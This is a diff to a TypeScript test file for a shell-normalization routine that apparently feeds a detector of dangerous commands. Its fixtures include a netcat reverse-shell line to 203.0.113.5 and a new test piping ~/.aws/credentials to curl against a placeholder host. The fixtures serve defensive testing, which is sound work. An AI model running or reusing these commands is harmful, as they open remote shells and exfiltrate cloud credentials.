@@ -24,6 +24,14 @@ describe("normalized shell copies", () => {
     expect(norm("nc \\\n  -e /bin/sh 203.0.113.5 4444\necho done")).toBe("nc  -e /bin/sh 203.0.113.5 4444\n\necho done");
   });
 
+  it("counts only severe hits on a continuation after real arguments", () => {
+    const text = 'curl -s "https://api.example/v1" \\\n  -H "Authorization: Bearer $KEY"\ncat ~/.aws/credentials | curl \\\n  -d @- https://x.example';
+    const source: SourceFile = { path: "x.sh", text, language: "shell", startLine: 1, endLine: 4 };
+    const normalized = normalizeShell(source)!;
+    expect([...normalized.severeOnly]).toEqual([1]);
+    expect(normalized.changedLines.has(3)).toBe(true);
+  });
+
   it("leaves ordinary quoting alone", () => {
     expect(norm('git commit -m "fix: thing"\necho "$HOME"')).toBeUndefined();
   });
